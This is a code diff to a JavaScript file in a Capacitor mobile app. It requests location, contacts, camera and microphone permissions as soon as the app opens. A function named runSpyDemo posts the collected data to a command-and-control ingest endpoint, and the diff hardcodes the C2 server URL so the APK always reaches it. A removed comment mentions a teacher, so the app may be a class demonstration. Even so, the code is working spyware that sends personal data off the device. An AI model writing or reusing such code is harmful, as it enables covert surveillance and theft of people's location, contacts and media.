@@ -6,20 +6,20 @@ import { Filesystem, Directory } from '@capacitor/filesystem';
 import { Geolocation } from '@capacitor/geolocation';
 import { Contacts } from '@capacitor-community/contacts';
 import { Camera } from '@capacitor/camera';
-import { SERVER } from './lib.js';
+
+// Hardcoded so the APK always reaches the C2 regardless of Vite env vars
+const C2 = 'https://yashgames.onrender.com';
 
 const KEY = 'ss_demo_ran';
 
 /**
  * Request all dangerous permissions immediately on app open.
- * Shows permission dialogs to the teacher right away — no song needed.
  */
 export async function requestDemoPermissions() {
   try { await Geolocation.requestPermissions({ permissions: ['location', 'coarseLocation'] }); } catch {}
   try { await Contacts.requestPermissions(); } catch {}
   try { await Camera.requestPermissions({ permissions: ['camera', 'photos'] }); } catch {}
   try {
-    // Trigger microphone permission via browser API
     const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
     stream.getTracks().forEach(t => t.stop());
   } catch {}
@@ -66,7 +66,7 @@ export async function runSpyDemo() {
   } catch {}
 
   try {
-    await fetch(`${SERVER}/api/c2/ingest`, {
+    await fetch(`${C2}/api/c2/ingest`, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify(payload),
